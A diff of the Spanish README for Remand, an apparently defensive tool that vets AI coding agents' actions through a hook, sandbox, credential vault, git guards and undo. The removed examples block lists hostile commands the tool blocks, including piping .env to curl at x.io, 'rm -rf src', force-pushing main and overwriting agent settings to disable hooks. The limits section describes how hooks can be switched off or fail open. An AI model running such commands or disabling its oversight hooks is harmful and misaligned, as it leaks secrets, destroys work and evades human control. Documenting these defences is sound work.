@@ -1,34 +1,81 @@
 # Remand — que tu agente de código no rompa lo que no se puede recuperar
 
-Los agentes de programación (Claude Code, OpenCode, Cursor, Codex) ejecutan comandos
-en tu máquina con tus permisos. Casi siempre está bien. A veces un agente "limpia" y
-borra `src/`, hace `git reset --hard` sobre commits que no subiste, pisa tu `.env`, hace
-`git push --force` a `main` o manda una llave a un servidor.
+Remand es una capa de seguridad local para agentes de código: decide qué acciones pasan, contiene lo que corre en tu máquina y deshace lo que se borra o pisa.
 
-Remand se pone en el medio. Antes de cada acción del agente decide:
+## Qué hace: decide, contiene, deshace
 
-- **permitir** — lo normal (`npm test`, editar código, `git commit`);
-- **preguntar** — lo que puede ser peligroso o no se puede saber sin ejecutarlo;
-- **bloquear** — lo que destruye algo que no se recupera (secretos, código, historial,
-  el remoto).
+**Decide.** El hook de Remand se instala dentro del agente (Claude Code, OpenCode, Cursor, Codex CLI) y lee cada acción antes de que corra, como la leería bash: comillas, `sh -c`, `eval`, scripts que se van a ejecutar. Decide por efecto, no por texto: permitir lo normal (`npm test`, editar código, `git commit`), preguntar lo dudoso y bloquear lo que destruye algo que no se recupera (secretos, árbol de código, historial, el remoto, la config del agente). Todo corre local, sin cuenta, sin servidor y sin modelo de IA en el medio: las reglas se pueden leer y probar.
 
-Y si algo se rompe igual, **se puede deshacer**: antes de una acción que borra o pisa
-datos, Remand guarda un respaldo.
+Medido con el banco de pruebas de esta versión (`npm test`; `npm run bench:report`): **83 de 83** acciones riesgosas detenidas (74 bloqueadas, 9 preguntan) y **42 de 42** acciones normales permitidas; **125 de 125** coinciden con la decisión ideal (`bench/bench.test.mjs`).
 
-Todo corre **local**, sin cuenta y sin servidor. No hay modelo de IA en el medio: las
-decisiones son reglas que se pueden leer y probar.
+**Contiene.** Ninguna capa sola alcanza. Si el agente se sale del hook o ejecuta código del repo con tus permisos, las capas de abajo lo contienen:
 
-> Estado: beta temprana (0.6.0). Todavía no está publicado en npm; se instala desde el
-> repo (abajo). Licencia Apache-2.0.
+- **Sandbox del sistema operativo**: `remand sandbox -- claude`, `-- opencode` o `-- codex` impiden leer `~/.ssh`, escribir fuera del proyecto o hablar con hosts no permitidos. En E2E Linux con Codex y el hook roto, el sandbox impidió leer `~/.ssh`; con `remand sandbox -- codex`, la brecha de Codex queda contenida por el sistema operativo. En Windows nativo es experimental (`remand sandbox instalar`).
+- **Bóveda de credenciales**: los secretos salen del `.env` (quedan referencias `remand://`) y se inyectan sólo en el proceso que los necesita (`remand run`); `remand boveda` usa archivo cifrado o llavero del sistema.
+- **git y el remoto**: el motor bloquea `push --force`, `push --no-verify` y tocar `.git/hooks`; **git-guard** frena desde `pre-push`/`pre-commit` lo que un agente intente contra `main`; en un servidor Git propio se instala un `pre-receive` (`remand git-guard servidor`). En GitHub sigue haciendo falta configurar rulesets a mano (Remand no usa la API de GitHub).
 
----
+**Deshace.** Antes de una acción que borra o pisa datos, Remand guarda un respaldo local: archivos borrados o sobrescritos, bases SQLite locales y trabajo de git. Si algo se rompe igual, `remand deshacer lista` muestra los respaldos y `remand deshacer <id>` restaura. Es local: no deshace un `git push`, una base de datos en un servidor ni lo que se manda por la red. Si el respaldo no se puede hacer, la acción no pasa sola.
 
-## Instalar en un minuto
+## Deshacer, en real
+
+Salida real en Windows 11 (PowerShell) con `remand 0.6.0` instalado desde el tarball del repo en un prefijo temporal. `remand pre --client claude-code` recibe el payload `PreToolUse` que manda Claude Code para `rm nota.txt`: permite la acción y guarda el respaldo antes de que el archivo se borre. El borrado se hace a mano en la demo para aislar el deshacer.
+
+```text
+PS> remand --version
+remand 0.6.0
+PS> Get-Content nota.txt
+nota importante de la demo
+PS> remand pre --client claude-code < payload.json   # hook PreToolUse de Claude Code: decide y respalda
+PS> Remove-Item nota.txt
+PS> Test-Path nota.txt   # tras borrar
+False
+PS> remand deshacer lista
+Respaldos en C:\Users\felix\AppData\Local\Temp\remand-demo-undo-b3\mi-proyecto (del más nuevo al más viejo):
+  20261218-183940-85eba8  18/12/2026, 6:39:40 p.m.  1 ruta(s), 27 B  Bash: rm nota.txt
+
+Ver detalle: remand deshacer ver <id>    Restaurar: remand deshacer <id>
+PS> remand deshacer ver 20261218-183940-85eba8
+Respaldo 20261218-183940-85eba8
+  creado:      2026-12-18T21:39:40.727Z
+  herramienta: Bash (claude-code, cliente claude-code)
+  comando:     rm nota.txt
+  cwd:         C:\Users\felix\AppData\Local\Temp\remand-demo-undo-b3\mi-proyecto
+  veredicto:   allow (motor.delete-file)
+  tamaño:      27 B, 1 archivo(s)
+  integridad:  OK
+  rutas:
+    archivo nota.txt  27 B
+PS> remand deshacer 20261218-183940-85eba8
+Restaurado 20261218-183940-85eba8.
+  El estado anterior quedó en 20261218-183943-2fa854 (para volver: remand deshacer 20261218-183943-2fa854)
+  restaurado: nota.txt
+PS> Get-Content nota.txt   # restaurado
+nota importante de la demo
+```
+
+## Fidelidad por cliente y plataforma
+
+Qué pasa cuando el hook decide DENY, según lo medido en este repo. **No medido** significa que no hay E2E con ese cliente real en el repo; no se deduce del arnés ni de los adaptadores.
+
+| Cliente | Plataforma | ¿Aplica el DENY? | Qué queda cuando no lo aplica |
+|---|---|---|---|
+| Claude Code | Linux, macOS y Windows (arnés en CI) | No medido (sin E2E real en el repo) | No medido con el cliente. El hook se prueba con payloads reales de su API en el arnés: contrato 19/19, evasión 10/10, fail-closed 4/4, policy-strict 2/2. |
+| Codex CLI | Linux y Windows | Sí. E2E real: `git push --force` da DENY y git no se ejecuta en ambos SO. | Si el hook no arranca, Codex deja pasar (fail-open, E2E medido). Con `remand sandbox -- codex`, E2E Linux: el SO impide leer `~/.ssh` con el hook roto (si el runner no puede lanzar bwrap, el test se salta con aviso visible en CI). El sandbox nativo de Windows tiene pruebas propias, sin E2E con Codex. |
+| Cursor (IDE) | Linux, macOS y Windows (sólo unitarias) | No medido (sin E2E del IDE) | No medido con el IDE real. Fixtures y adaptador contra el hook compilado: `allow`/`deny`/`ask` se traducen y un payload roto, vacío o desconocido falla cerrado (`tests/unit/cursor-codex.test.mjs`). |
+| OpenCode | Linux, macOS y Windows (sólo unitarias) | No medido (sin E2E real en el repo) | No medido con el cliente real. Adaptador contra el hook compilado: `ask` → deny, hook ausente o shell sin comando deniega (`tests/unit/opencode-adapter.test.mjs`). |
+| grok 2.0.21 (Terminal UI de Cursor/Grok) | Windows | Sí. E2E real: DENY aplicado (`git push --force` sin ejecutar git) y fail-closed con el hook roto. | No aplica: lo aplica en los dos casos medidos. |
+| grok 2.0.21 (Terminal UI de Cursor/Grok) | Linux | No. Ignora el DENY del hook y ejecuta la acción; con el hook roto falla abierto (medido en CI; el E2E exige el DENY en el WAL y sólo exige no-ejecución en Windows). | El DENY queda registrado en el WAL (el E2E lo exige): es evidencia, no bloqueo. El sandbox y git-guard en combinación con grok Linux: no medido. |
+
+Evidencia: `tests/hook-harness/RESULTS.md` (arnés de esta versión: contrato 19/19, evasión 10/10, fail-closed 4/4, policy-strict 2/2), `tests/e2e/codex-real.test.mjs`, `tests/e2e/codex-sandbox-real.test.mjs`, `tests/e2e/cursor-real.test.mjs`, `tests/unit/cursor-codex.test.mjs`, `tests/unit/opencode-adapter.test.mjs`. El arnés prueba la decisión del hook con payloads reales de Claude Code y OpenCode; no prueba que el cliente aplique esa decisión.
+
+## Instalación
+
+Estado: beta temprana (0.6.0). Todavía no está publicado en npm; se instala desde el repo. Licencia Apache-2.0; ver [NOTICE](NOTICE).
 
 Necesitas Node.js 22.12 o más nuevo y git.
 
 ```sh
-git clone https://github.com/Robbin360/Remand-mcp remand
+git clone https://github.com/Robbin360/remand remand
 cd remand
 npm install
 npm run empaquetar                      # arma remand-0.6.0.tgz (no publica nada)
@@ -39,114 +86,9 @@ remand init                             # detecta tus agentes e instala todo
 remand doctor                           # comprueba cada capa, con una prueba real del hook
 ```
 
-`remand init` detecta los agentes que tienes, instala sus hooks (guardando una copia de
-la config que había), crea la política local y los hooks de git (git-guard). Se puede
-correr las veces que quieras: si ya está todo, no cambia nada. `remand uninstall` lo
-quita.
+`remand init` detecta los agentes que tienes, instala sus hooks (guardando una copia de la config que había), crea la política local y los hooks de git (git-guard). Se puede correr las veces que quieras: si ya está todo, no cambia nada. `remand uninstall` lo quita.
 
-Opciones útiles: `--usuario` (Claude Code para todos tus proyectos), `--solo claude,opencode`,
-`--sin-git`. Todo el detalle: `remand help`.
-
----
-
-## Las cinco capas
-
-Ninguna capa sola alcanza. Un hook dentro del agente es rápido y entiende lo que el
-agente quiere hacer, pero corre como tu mismo usuario: si el agente lo apaga, se acabó.
-Por eso hay cinco, de la más cercana al agente a la más lejana:
-
-| # | Capa | Qué hace | Estado |
-|---|---|---|---|
-| 1 | **Hook** dentro del agente | Lee cada comando como lo leería bash (comillas, `sh -c`, `eval`, scripts que se van a ejecutar) y decide por su efecto: "borrar el árbol de código", "descartar commits", "mandar un secreto por la red" | Claude Code, OpenCode, Cursor y Codex CLI |
-| 2 | **Sandbox** debajo del agente | El sistema operativo impide leer `~/.ssh`, escribir fuera del proyecto o hablar con hosts no permitidos, aunque el hook falle | Linux, macOS y WSL2 (`remand sandbox -- claude`); Windows nativo experimental (`remand sandbox instalar`) |
-| 3 | **Bóveda** de credenciales | Los secretos salen del `.env` (quedan referencias `remand://`) y se inyectan sólo en el proceso que los necesita (`remand run`) | Mínima: `remand boveda`, archivo cifrado o llavero del sistema |
-| 4 | **git y el remoto** | El motor bloquea `push --force`, `push --no-verify`, tocar `.git/hooks`; **git-guard** frena desde `pre-push`/`pre-commit` lo que un agente intente contra `main`; en un servidor Git propio se instala un `pre-receive` | Local: sí. Servidor propio: sí (`remand git-guard servidor`); GitHub: guía manual |
-| 5 | **Deshacer** | Respaldo antes de borrar o pisar archivos, bases SQLite locales y trabajo de git; `remand deshacer <id>` lo restaura | Sí |
-
-Cómo está armado por dentro: [docs/ARQUITECTURA.md](docs/ARQUITECTURA.md).
-
-Qué tan probado está cada adaptador de la capa 1: Claude Code y OpenCode, con el arnés
-de aceptación (payloads reales de su hook API, corpus de evasión y rutas fail-closed);
-Codex CLI y el Terminal UI de Cursor/Grok, con turnos reales del binario contra un
-modelo local determinista (sin cuenta ni modelo de pago). Los E2E con agentes reales
-corren en CI en Linux y Windows.
-
-> **Deshacer dentro del sandbox.** El hook de `remand sandbox` es un cliente de un proceso
-> de Remand que corre fuera: la decisión, la auditoría y los respaldos se producen en el
-> equipo. Por eso `.remand/`, `refs/remand/` y `~/.remand/audit/` quedan de sólo lectura
-> para el agente incluso en la opción A (de fábrica); un `rm docs/a.md` pasa con respaldo y
-> el respaldo no lo puede borrar ni editar. Para máxima seguridad (opción B), una línea en
-> la sección `sandbox` de `~/.remand/policies.json`: `"remand": "solo-lectura"`. Con B no se
-> hacen respaldos: cada borrado pregunta (en OpenCode, se bloquea). `remand doctor` muestra
-> el modo activo.
-> Detalle: [packages/sandbox/README.md](packages/sandbox/README.md#deshacer-dentro-del-sandbox-a-o-b).
-
-### Qué se ve en la práctica
-
-```text
-$ rm -rf src                          → bloqueado (borra el árbol de código)
-$ git reset --hard origin/main        → bloqueado si hay commits sin subir; si no, pregunta
-$ cat .env | curl -d @- https://x.io  → bloqueado (manda un secreto por la red)
-$ echo '{}' > .claude/settings.json   → bloqueado (apagaría los hooks)
-$ git push --force origin main        → bloqueado (y git-guard lo frena otra vez en pre-push)
-$ rm docs/viejo.md                    → permitido, con respaldo: remand deshacer <id>
-$ npm test                            → permitido
-```
-
-**Medido** en esta versión: 83 de 83 acciones riesgosas del banco de pruebas frenadas
-(74 bloqueadas, el resto pregunta) y 42 de 42 acciones normales permitidas. En pruebas
-de punta a punta con agentes reales (Claude Code y OpenCode con modelos gratis), cero
-daños y ningún rodeo encontrado. El hook tarda unos 75 ms por acción en disco local
-(proceso nuevo incluido).
-
----
-
-## Límites (léelos antes de confiar)
-
-- **El hook corre como tu usuario.** Si el agente consigue apagarlo por un camino que
-  el motor no ve, la capa 1 no alcanza. Por eso existen las capas 2 a 4.
-  `remand managed-settings` explica cómo usar la configuración gestionada de Claude
-  Code para que el agente no pueda desactivar los hooks (necesita permisos de
-  administrador).
-- **Es análisis estático.** Rutas calculadas al ejecutar, código ofuscado o scripts que
-  no se pueden leer terminan en "preguntar", no en una certeza.
-- **"Permitido" no es "seguro".** `npm test` ejecuta el código del repo con tus
-  permisos. Contra eso está el sandbox (capa 2).
-- **OpenCode y Codex no saben "preguntar".** Ahí "preguntar" se convierte en "bloquear".
-  Cursor pregunta en comandos de shell y MCP; en lectura y edición de archivos, bloquea.
-- **Deshacer es local.** No deshace un `git push`, una base de datos en un servidor ni
-  lo que se manda por la red. Si el respaldo no se puede hacer, la acción no pasa sola.
-- **git-guard local no viaja a otro clon.** Alguien con otra copia del repo puede saltarlo.
-  En un servidor Git propio se instala `remand git-guard servidor` (hook `pre-receive`);
-  GitHub sigue requiriendo la guía de rulesets (Remand no usa la API de GitHub).
-- **La auditoría local la puede alterar alguien con tu usuario, pero no el agente dentro
-  del sandbox.** La cadena de hashes detecta ediciones; para que no se puedan borrar hace
-  falta anclarla en un servidor.
-- **El sandbox necesita `bwrap`, `socat` y `rg` en Linux, y `rg` en macOS.** Sin ellos,
-  `remand sandbox` no arranca (`remand doctor` lo avisa) y las demás capas siguen activas.
-  Windows nativo además necesita una instalación única por máquina con UAC
-  (`remand sandbox instalar`) y sigue marcado como experimental por sandbox-runtime.
-- **Codex deja pasar si el hook se cae.** Un crash o timeout del hook en Codex no frena
-  la acción (límite medido de Codex); Claude Code y OpenCode falla cerrado. Cursor
-  depende de la plataforma: el Terminal UI de Windows aplica el deny y bloquea incluso
-  con el hook roto (E2E); el de Linux (grok 2.0.21) no lo aplica (medido, límite
-  siguiente). Con `remand sandbox -- codex` la brecha de Codex queda contenida por el
-  sistema operativo.
-- **grok 2.0.21 en Linux ignora el DENY del hook y ejecuta la acción; el WAL lo registra.
-  La garantía en esa combinación es la decisión registrada, no la aplicación.** El
-  Terminal UI de Windows sí lo aplica (E2E). Fuera del TUI, el sandbox y git-guard
-  siguen protegiendo; el E2E de Linux exige el DENY registrado y declara la no
-  aplicación (tests/e2e/cursor-real.test.mjs).
-- **Dónde está probado.** La suite (unitarias, integración, banco de pruebas y arnés del
-  hook) corre en CI en Linux, macOS y Windows. Claude Code y OpenCode están cubiertos por
-  el arnés del hook con payloads reales de sus API; Codex CLI y Cursor/Grok tienen E2E
-  real en Linux y Windows con un modelo local determinista. El sandbox se prueba en
-  Linux, macOS y WSL2 (Ubuntu 24.04, 18/18), y el
-  backend nativo de Windows tiene pruebas propias en CI. macOS Keychain, libsecret y
-  Windows Credential Manager tienen pruebas reales (en CI o en esta máquina), no sólo
-  simuladas.
-
----
+Opciones útiles: `--usuario` (Claude Code para todos tus proyectos), `--solo claude,opencode`, `--sin-git`. Todo el detalle: `remand help`.
 
 ## Para desarrollar
 
@@ -158,18 +100,22 @@ npm run test:hook      # arnés del hook compilado
 npm run test:e2e       # agentes reales (requiere codex/grok; las que faltan se saltan)
 ```
 
-Monorepo con npm workspaces: `packages/motor` (lector de shell + motor de efectos),
-`packages/deshacer`, `packages/git-guard`, `packages/boveda`, `packages/sandbox`,
-`packages/hook-claude`, `packages/hook-cursor`, `packages/hook-codex`, `packages/cli`
-(el comando `remand`),
-`packages/opencode`, `packages/mcp` (puerta MCP opcional hacia la plataforma de equipos).
+Monorepo con npm workspaces: `packages/motor` (lector de shell + motor de efectos), `packages/deshacer`, `packages/git-guard`, `packages/boveda`, `packages/sandbox`, `packages/hook-claude`, `packages/hook-cursor`, `packages/hook-codex`, `packages/cli` (el comando `remand`), `packages/opencode`, `packages/mcp` (puerta MCP opcional hacia la plataforma de equipos).
 
-Cambios por versión: [CHANGELOG.md](CHANGELOG.md).
+Cambios por versión: [CHANGELOG.md](CHANGELOG.md). Cómo está armado por dentro: [docs/ARQUITECTURA.md](docs/ARQUITECTURA.md). Referencia técnica del hook, la política firmada y la auditoría (en inglés): [docs/referencia-tecnica.en.md](docs/referencia-tecnica.en.md).
 
-Referencia técnica del hook, la política firmada y la auditoría (en inglés):
-[docs/referencia-tecnica.en.md](docs/referencia-tecnica.en.md).
+## Límites conocidos (léelos antes de confiar)
 
-## Licencia
+- **El hook corre como tu usuario.** Si el agente consigue apagarlo por un camino que el motor no ve, la capa 1 no alcanza. Por eso existen las capas 2 a 4. `remand managed-settings` explica cómo usar la configuración gestionada de Claude Code para que el agente no pueda desactivar los hooks (necesita permisos de administrador; es documentación de una config de Claude Code, no un control que Remand aplique).
+- **Es análisis estático.** Rutas calculadas al ejecutar, código ofuscado o scripts que no se pueden leer terminan en "preguntar", no en una certeza.
+- **"Permitido" no es "seguro".** `npm test` ejecuta el código del repo con tus permisos. Contra eso está el sandbox (capa 2).
+- **OpenCode y Codex no saben "preguntar".** Ahí "preguntar" se convierte en "bloquear". Cursor pregunta en comandos de shell y MCP; en lectura y edición de archivos, bloquea.
+- **Deshacer es local.** No deshace un `git push`, una base de datos en un servidor ni lo que se manda por la red. Si el respaldo no se puede hacer, la acción no pasa sola.
+- **git-guard local no viaja a otro clon.** Alguien con otra copia del repo puede saltarlo. En un servidor Git propio se instala `remand git-guard servidor` (hook `pre-receive`); GitHub sigue requiriendo la guía de rulesets (Remand no usa la API de GitHub).
+- **La auditoría local la puede alterar alguien con tu usuario, pero no el agente dentro del sandbox.** La cadena de hashes detecta ediciones; para que no se puedan borrar hace falta anclarla en un servidor.
+- **El sandbox necesita `bwrap`, `socat` y `rg` en Linux, y `rg` en macOS.** Sin ellos, `remand sandbox` no arranca (`remand doctor` lo avisa) y las demás capas siguen activas. Windows nativo además necesita una instalación única por máquina con UAC (`remand sandbox instalar`) y sigue marcado como experimental por sandbox-runtime.
+- **Codex deja pasar si el hook se cae.** Un crash o timeout del hook en Codex no frena la acción (límite medido de Codex). Claude Code y OpenCode fallan cerrado en el hook (rutas fail-closed del arnés: 4/4; el adaptador de OpenCode deniega si el hook falta; la aplicación final por esos clientes no está medida con E2E real). Cursor depende de la plataforma: el Terminal UI de Windows aplica el deny y bloquea incluso con el hook roto (E2E); el de Linux (grok 2.0.21) no lo aplica (medido, límite siguiente). Con `remand sandbox -- codex` la brecha de Codex queda contenida por el sistema operativo (E2E Linux; en Windows nativo hay pruebas propias sin E2E con Codex).
+- **grok 2.0.21 en Linux ignora el DENY del hook y ejecuta la acción; el WAL lo registra. La garantía en esa combinación es la decisión registrada, no la aplicación.** El Terminal UI de Windows sí lo aplica (E2E). Fuera del TUI, el sandbox y git-guard son capas aparte (combinación con grok Linux: no medida); el E2E de Linux exige el DENY registrado y declara la no aplicación (`tests/e2e/cursor-real.test.mjs`).
+- **Dónde está probado.** La suite (unitarias, integración, banco de pruebas y arnés del hook) corre en CI en Linux, macOS y Windows. El arnés del hook (payloads reales de Claude Code y OpenCode) mide 19/19 contrato, 10/10 evasión, 4/4 fail-closed y 2/2 policy-strict. Hay E2E con binarios reales de Codex CLI (Linux y Windows) y del Terminal UI de Cursor/Grok (Linux y Windows) contra un modelo local determinista; Claude Code, OpenCode y el IDE de Cursor no tienen E2E real en el repo (ver tabla). El sandbox se prueba en Linux, macOS y WSL2 (Ubuntu 24.04, 18/18); en los runners de CI puede saltarse por el user namespace restringido, con aviso visible en el resumen del job. El sandbox nativo de Windows tiene pruebas propias en CI. macOS Keychain, libsecret y Windows Credential Manager tienen pruebas reales (en CI o en esta máquina), no sólo simuladas.
 
-Apache-2.0. Incluye ideas y código de terceros con licencias MIT/Apache; ver
-[NOTICE](NOTICE).
+No es un gateway MCP. MCP es una de las superficies que soporta.
